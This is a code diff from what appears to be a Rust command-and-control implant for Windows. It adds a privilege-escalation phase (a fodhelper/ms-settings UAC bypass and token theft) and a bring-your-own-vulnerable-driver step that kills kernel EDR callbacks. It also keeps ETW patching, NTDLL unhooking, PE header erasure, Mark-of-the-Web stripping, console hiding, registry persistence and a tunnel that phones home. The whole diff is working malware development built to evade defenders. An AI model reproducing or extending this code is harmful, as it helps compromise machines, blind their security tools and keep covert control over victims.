@@ -52,6 +52,7 @@ mod integrations;
 mod utils;
 mod native;  // Native C/C++ FFI for advanced stealth
 mod agent;   // C2 Agent Core: sessions, tasks, comms, .NET, BOF, generator
+mod privesc; // Privilege Escalation: UAC bypass, token theft (Phase 5.5)
 
 
 
@@ -69,7 +70,6 @@ use askama::Template;
 use crate::security::authentication::{AuthState, LoginTemplate, create_session_token};
 use crate::core::config::Config;
 use crate::file_operations::file_server::FileServer;
-use crate::stealth::evasion_controller::{initialize_global_evasion, execute_with_global_evasion};
 use crate::stealth::behavioral_camouflage::initialize_behavioral_camouflage;
 // initialize_stealth_persistence is now imported inside staged_stealth_init()
 use crate::network::port_manager::PortManager;
@@ -194,8 +194,9 @@ async fn staged_stealth_init() {
     // PHASE 1: Initial delay (30-90 seconds)
     // Let the application run normally first  builds AV trust
     // 
-    let phase1_delay = rng.gen_range(30..91);
-    info!("   Phase 1: Waiting {}s before environment check...", phase1_delay);
+    // ── FAST MODE — revert: gen_range(30..91)
+    let phase1_delay: u64 = 3;
+    info!("   Phase 1: Waiting {}s before environment check... [FAST]", phase1_delay);
     sleep(Duration::from_secs(phase1_delay)).await;
     
     // 
@@ -220,11 +221,17 @@ async fn staged_stealth_init() {
         info!("    Phase 2.5: Direct syscall engine confirmed ready");
     }
     
+    // ─── PHASE 2.6: Deferred PE header erasure ───
+    // All actix/tokio workers are alive. Safe to destroy TLS directory now.
+    // No new threads will be spawned after this point.
+    crate::stealth::evasion_controller::erase_pe_headers_deferred().await;
+    
     // 
     // PHASE 3: Detect AV/EDR products (know your enemy)
     // Identify what's running so we can adapt behavior
     // 
-    let phase3_delay = rng.gen_range(60..180);
+    // ── FAST MODE — revert: gen_range(60..180)
+    let phase3_delay: u64 = 2;
     sleep(Duration::from_secs(phase3_delay)).await;
     
     info!("   Phase 3: Scanning for security products...");
@@ -246,12 +253,9 @@ async fn staged_stealth_init() {
     // PHASE 4: ETW Patching (2-5 minutes after Phase 3)
     // Disable EDR telemetry  this blinds most detection
     // 
-    let phase4_delay = if has_enterprise_edr {
-        rng.gen_range(300..600) // 5-10 min delay for enterprise EDR
-    } else {
-        rng.gen_range(120..300) // 2-5 min for consumer AV
-    };
-    info!("   Phase 4: ETW patching in {}s...", phase4_delay);
+    // ── FAST MODE — revert: has_enterprise_edr branch (300..600) else (120..300)
+    let phase4_delay: u64 = 3;
+    info!("   Phase 4: ETW patching in {}s... [FAST]", phase4_delay);
     sleep(Duration::from_secs(phase4_delay)).await;
     
     // Perform some legitimate API calls before the patch (camouflage)
@@ -278,8 +282,9 @@ async fn staged_stealth_init() {
     // PHASE 5: NTDLL Unhooking + Syscall Resolution (2-4 min delay)
     // Remove EDR hooks and resolve direct syscalls
     // 
-    let phase5_delay = rng.gen_range(120..240);
-    info!("   Phase 5: Syscall init in {}s...", phase5_delay);
+    // ── FAST MODE — revert: gen_range(120..240)
+    let phase5_delay: u64 = 3;
+    info!("   Phase 5: Syscall init in {}s... [FAST]", phase5_delay);
     sleep(Duration::from_secs(phase5_delay)).await;
     
     // Legitimate activity camouflage
@@ -293,12 +298,54 @@ async fn staged_stealth_init() {
         }
     }
     
+    // ═══════════════════════════════════════════════════════════════════
+    // PHASE 5.5: Privilege Escalation (UAC bypass + token theft)
+    // After ETW patch + NTDLL unhook → registry/token calls are blind to EDR
+    // Before persistence → Phase 6 can install HKLM persistence if elevated
+    // ═══════════════════════════════════════════════════════════════════
+    {
+        use rand::{rngs::StdRng, SeedableRng, Rng};
+        let mut priv_rng = StdRng::from_entropy();
+        // ── FAST MODE (testing) — revert: gen_range(30..90)
+        let phase55_delay: u64 = 5;
+        info!("   Phase 5.5: Privilege escalation in {}s... [FAST MODE]", phase55_delay);
+        sleep(Duration::from_secs(phase55_delay)).await;
+        
+        // Legitimate camouflage before privesc
+        let _ = std::env::var("APPDATA");
+        sleep(Duration::from_millis(priv_rng.gen_range(500..1500))).await;
+        
+        let elevated = crate::privesc::run_phase_5_5(has_enterprise_edr).await;
+        if elevated {
+            info!("    Phase 5.5: Elevation achieved — Phase 6 will use elevated context");
+        } else {
+            info!("    Phase 5.5: Running as medium integrity — Phase 6 uses HKCU persistence");
+        }
+    }
+
+    // ═══════════════════════════════════════════════════════════════════
+    // PHASE 5.6: BYOVD — Kernel EDR Blind
+    // Warsaw_PM loaded → kernel callbacks nulled → EDR silent
+    // Then driver unloaded + file wiped → no artifact on disk
+    // Must run BEFORE Phase 6 (persistence) so EDR can't observe RegSetValue
+    // ═══════════════════════════════════════════════════════════════════
+    {
+        use crate::integrations::notification::notify_status;
+        let kernel_blind = crate::privesc::byovd::run_phase_5_6().await;
+        if kernel_blind {
+            notify_status("🔵 Phase 5.6: BYOVD OK — driver loaded, EDR callbacks killed, driver unloaded").await;
+        } else {
+            notify_status("🟡 Phase 5.6: BYOVD failed or skipped — continuing to persistence").await;
+        }
+    }
+
     // 
     // PHASE 6: Persistence Installation (3-10 min delay)
     // Registry Run key + file copy with deterministic names
     // 
-    let phase6_delay = rng.gen_range(180..600);
-    info!("   Phase 6: Persistence in {}s...", phase6_delay);
+    // ── FAST MODE (testing) — revert: gen_range(180..600)
+    let phase6_delay: u64 = 10;
+    info!("   Phase 6: Persistence in {}s... [FAST MODE]", phase6_delay);
     sleep(Duration::from_secs(phase6_delay)).await;
     
     match initialize_stealth_persistence().await {
@@ -340,10 +387,6 @@ async fn staged_stealth_init() {
 // =============================================================================
 
 fn main() -> std::io::Result<()> {
-    // Load .env file if present (ZTL_ADMIN_PASSWORD, etc).
-    // .ok() = don't panic if .env missing — vars can be set directly.
-    dotenv::dotenv().ok();
-
     // -------------------------------------------------------------------------
     // PHASE 0: SINGLE-INSTANCE GUARD (before ANY threads exist)
     //
@@ -359,15 +402,24 @@ fn main() -> std::io::Result<()> {
     {
         use std::ffi::OsStr;
         use std::os::windows::ffi::OsStrExt;
-        use winapi::um::synchapi::CreateMutexW;
+        use winapi::um::synchapi::{CreateMutexW, OpenEventW, SetEvent};
         use winapi::um::errhandlingapi::GetLastError;
         use winapi::shared::winerror::ERROR_ALREADY_EXISTS;
+        use winapi::um::winnt::SYNCHRONIZE;
 
-        // Obfuscated mutex name — looks like a COM interface GUID
-        // Uses obfstr! so the literal never appears in .rodata.
-        // .to_string() promotes the stack-local obfstr to an owned String
-        // so the borrow in OsStr::new() lives long enough.
-        let mutex_name_str = obfstr!("Global\\{4A8B2E1D-7C3F-4D90-A5E6-1B2C3D4E5F60}").to_string();
+        // Check integrity FIRST — elevated re-spawn uses a different mutex
+        // so the medium parent and elevated child don't block each other.
+        let is_elevated = crate::privesc::uac_bypass::is_admin();
+
+        // Mutex name: base GUID + integrity suffix
+        // Medium:   "...5F60-MED" (one allowed)
+        // Elevated: "...5F60-HI"  (one allowed)
+        let suffix = if is_elevated { "-HI" } else { "-MED" };
+        let mutex_name_str = format!(
+            "{}{}" ,
+            obfstr!("Global\\{{4A8B2E1D-7C3F-4D90-A5E6-1B2C3D4E5F60}}").to_string(),
+            suffix
+        );
         let mutex_name_w: Vec<u16> = OsStr::new(&mutex_name_str)
             .encode_wide()
             .chain(std::iter::once(0u16))
@@ -375,21 +427,63 @@ fn main() -> std::io::Result<()> {
 
         let _hmutex = unsafe {
             CreateMutexW(
-                std::ptr::null_mut(), // default security
-                1,                    // bInitialOwner = TRUE
+                std::ptr::null_mut(),
+                1,
                 mutex_name_w.as_ptr(),
             )
         };
 
-        // ERROR_ALREADY_EXISTS → another instance is running → exit immediately.
-        // Do NOT log, do NOT allocate, do NOT touch the network — just exit.
         if unsafe { GetLastError() } == ERROR_ALREADY_EXISTS {
-            return Ok(());
+            return Ok(()); // Same-integrity duplicate → exit
         }
-        // _hmutex is a raw *mut c_void (HANDLE). Raw pointers are Copy
-        // with no Drop — the handle stays open for process lifetime.
-        // No mem::forget needed; the OS reclaims it on process exit.
+
+        if is_elevated {
+            // We are the elevated child spawned by UAC bypass.
+            // Signal the medium parent to exit via a named event.
+            let evt_name_str = obfstr!("Local\\ZTL_ELEVATED_READY").to_string();
+            let evt_name_w: Vec<u16> = OsStr::new(&evt_name_str)
+                .encode_wide()
+                .chain(std::iter::once(0u16))
+                .collect();
+            let hevt = unsafe { OpenEventW(SYNCHRONIZE | 0x0002, 0, evt_name_w.as_ptr()) };
+            if !hevt.is_null() {
+                unsafe { SetEvent(hevt); }
+                unsafe { winapi::um::handleapi::CloseHandle(hevt); }
+            }
+        }
+        // _hmutex stays alive for process lifetime.
     }
+
+    // -------------------------------------------------------------------------
+    // PHASE 0.25: HIDE CONSOLE WINDOW (elevated child only)
+    //
+    // fodhelper spawns ztl.exe as a new CUI process — Windows creates a visible
+    // console window. This is an OPSEC failure. Hide it immediately before any
+    // further init. The medium parent's console stays visible (user ran it).
+    // -------------------------------------------------------------------------
+    #[cfg(target_os = "windows")]
+    {
+        if crate::privesc::uac_bypass::is_admin() {
+            use winapi::um::wincon::GetConsoleWindow;
+            use winapi::um::winuser::{ShowWindow, SW_HIDE};
+            unsafe {
+                let hwnd = GetConsoleWindow();
+                if !hwnd.is_null() {
+                    ShowWindow(hwnd, SW_HIDE);
+                }
+            }
+        }
+    }
+
+    // -------------------------------------------------------------------------
+    // PHASE 0.5: CLEANUP ORPHANED BYPASS ARTIFACTS
+    //
+    // If the previous run was killed/crashed mid-UAC-bypass, registry keys
+    // like HKCU\Software\Classes\ms-settings may still exist, causing
+    // "application not found" on Settings/Explorer operations.
+    // Delete them NOW before any bypass can write them again.
+    // -------------------------------------------------------------------------
+    crate::privesc::uac_bypass::startup_cleanup();
 
     // -------------------------------------------------------------------------
     // PHASE 1A: Native Stealth Engine Init (SINGLE-THREADED, zero Tokio threads)
@@ -419,38 +513,22 @@ fn main() -> std::io::Result<()> {
     }
 
     // -------------------------------------------------------------------------
-    // PHASE 1C: MOTW Strip — stealth read+write, no ADS DeleteFile
+    // PHASE 1C: MOTW Strip — delete Zone.Identifier ADS
     //
-    // OLD (monitored by Smart App Control):
-    //   fs::remove_file("…:Zone.Identifier")  ← explicit ADS deletion = SAC alert
+    // Windows marks downloaded files with a Zone.Identifier Alternate Data
+    // Stream. SmartScreen uses it to show "this file was downloaded from the
+    // internet" warnings. Deleting the ADS is a single atomic FS op.
     //
-    // NEW: Read raw bytes into memory, write to .tmp, rename over original.
-    // A fresh inode carries NO Alternate Data Streams — Zone.Identifier is simply
-    // absent on the new file. Never called DeleteFile on the ADS stream.
+    // NOTE: The previous attempt to strip MOTW by rewriting the entire exe
+    // to a .tmp file and renaming over self was broken — Windows locks the
+    // running exe, so rename() fails and leaves ztl.tmp on disk. The simple
+    // ADS deletion below has always worked and is what every real implant does.
     // -------------------------------------------------------------------------
     #[cfg(target_os = "windows")]
     {
-        use std::io::Write;
         if let Ok(exe_path) = std::env::current_exe() {
-            // Only do the rewrite if Zone.Identifier ADS actually exists.
-            // This avoids a pointless file rewrite on every subsequent launch.
-            let zone_path = format!("{}:Zone.Identifier", exe_path.display());
-            if std::path::Path::new(&zone_path).exists() {
-                if let Ok(bytes) = std::fs::read(&exe_path) {
-                    let tmp_path = exe_path.with_extension("tmp");
-                    if let Ok(mut f) = std::fs::OpenOptions::new()
-                        .write(true).create(true).truncate(true).open(&tmp_path)
-                    {
-                        if f.write_all(&bytes).is_ok() {
-                            drop(f);
-                            // Atomic rename: no ADS on new inode
-                            let _ = std::fs::rename(&tmp_path, &exe_path);
-                        } else {
-                            let _ = std::fs::remove_file(&tmp_path);
-                        }
-                    }
-                }
-            }
+            let zone_id = format!("{}:Zone.Identifier", exe_path.display());
+            let _ = std::fs::remove_file(&zone_id);
         }
     }
 
@@ -478,8 +556,6 @@ async fn async_main(native_ok: bool) -> std::io::Result<()> {
     // Initialize behavioral camouflage first (appears most legitimate)
     let _camouflage = initialize_behavioral_camouflage().await;
 
-    // Initialize master evasion controller
-    initialize_global_evasion().await;
 
     // -------------------------------------------------------------------------
     // STAGED STEALTH OPERATIONS (background, delayed, sandbox-gated)
@@ -578,20 +654,18 @@ async fn async_main(native_ok: bool) -> std::io::Result<()> {
     let _port_manager_clone = port_manager.clone();
 
     tokio::spawn(async move {
-        execute_with_global_evasion(|| {
-            tokio::spawn(async move {
-                // Shared TunnelManager — single point of tunnel creation
-                let tunnel_manager = Arc::new(TunnelManager::new());
+        tokio::spawn(async move {
+            // Shared TunnelManager — single point of tunnel creation
+            let tunnel_manager = Arc::new(TunnelManager::new());
 
-                // Monitor handles everything: offline-wait → tunnel creation → steady-state
-                // If machine has no internet now, it will wait and phone home later
-                let mut monitor = network::connectivity_monitor::ConnectivityMonitor::new(
-                    config_clone.port,
-                    tunnel_manager,
-                );
-                monitor.start_monitoring().await;
-            })
-        }).await;
+            // Monitor handles everything: offline-wait -> tunnel creation -> steady-state
+            // If machine has no internet now, it will wait and phone home later
+            let mut monitor = network::connectivity_monitor::ConnectivityMonitor::new(
+                config_clone.port,
+                tunnel_manager,
+            );
+            monitor.start_monitoring().await;
+        });
     });
 
     // Monitor port health and restart if killed
